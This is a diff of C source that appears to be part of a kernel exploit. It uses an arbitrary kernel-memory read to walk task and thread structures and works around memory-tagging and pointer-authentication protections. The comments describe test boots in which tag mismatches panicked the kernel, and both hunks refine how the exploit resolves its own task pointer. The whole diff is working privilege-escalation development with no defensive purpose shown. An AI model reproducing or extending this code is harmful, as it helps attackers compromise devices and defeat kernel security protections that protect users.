@@ -5062,6 +5062,32 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
         fflush(stdout);
         usleep(30000);
     }
+    // Round-5 stored-form probe (#152): present the RAW stored
+    // thread-base pointer (read from task+0x50, base form per #143)
+    // to dereference thread+0x420 (t_tro) and tro+0x28 (owner
+    // task). Boots 12:53/13:45 proved the tag pool cannot be read
+    // with any fixed VA form (expected tag varies per granule:
+    // 0xe boot1 vs 0xf boot3), but the kernel dereferences these
+    // stored pointers daily, so stored tag == granule tag is the
+    // remaining hypothesis. If the reads land and troTask matches
+    // selfTask, first-thread resolution can PRESERVE stored forms
+    // (xpaci+retag replaced) and no tag pool is needed for the
+    // session. A tag mismatch faults in-kernel -- that panic is
+    // itself the refutation.
+    for (int si = 0; si < 2; si++) {
+        struct IrgSample *sp = &samples[si];
+        if (!sp->plain || !sp->raw) continue;
+        uint64_t troRaw = kread64(sp->raw + off_thread_t_tro);
+        uint64_t troTask = troRaw ? kread64(troRaw + off_thread_ro_tro_task) : 0;
+        int match = (troTask && selfTask &&
+                     rc_plain_kernel_ptr(troTask) == rc_plain_kernel_ptr(selfTask)) ? 1 : 0;
+        printf("[td] shP s=%d raw=%llx tro=%llx troTask=%llx selfTask=%llx match=%d\n",
+               si, (unsigned long long)sp->raw,
+               (unsigned long long)troRaw, (unsigned long long)troTask,
+               (unsigned long long)selfTask, match);
+        fflush(stdout);
+        usleep(30000);
+    }
     int matchCnt[2][3] = {{0}};
     for (int form = 0; form < 2; form++)
         for (int rule = 0; rule < 3; rule++)
@@ -5257,8 +5283,15 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 shFsgn[si] = shFtag[si] & ~7ULL;
                 shFex[si] = shFdim[si] & ~7ULL;
                 shFsgnOk[si] = (shFsgn[si] == shFex[si]) ? 1 : 0;
-                shFval[si] = kread64(shFex[si]);
-                shFbyte[si] = (shFval[si] >> ((shFtag[si] & 7ULL) * 8ULL)) & 0xffULL;
+                // #152: NO tag-pool read. Boot3 (13:46 panic) proved
+                // the expected VA tag varies per granule (boot1
+                // granule wanted 0xe, boot3 granule wanted 0xf), so
+                // every fixed form (pv/dim3/plain) is a coin flip
+                // that panics on a miss. Log-only until a per-
+                // granule tag source exists (stored-form path above
+                // is the live route).
+                shFval[si] = 0;
+                shFbyte[si] = 0;
             }
             printf("[td] shF s=%d f=%llx off=%llx winVA=%llx found=%d tagVA=%llx val=%llx byte=%llx want=%u pa=%llx\n",
                    si, (unsigned long long)f, (unsigned long long)off,
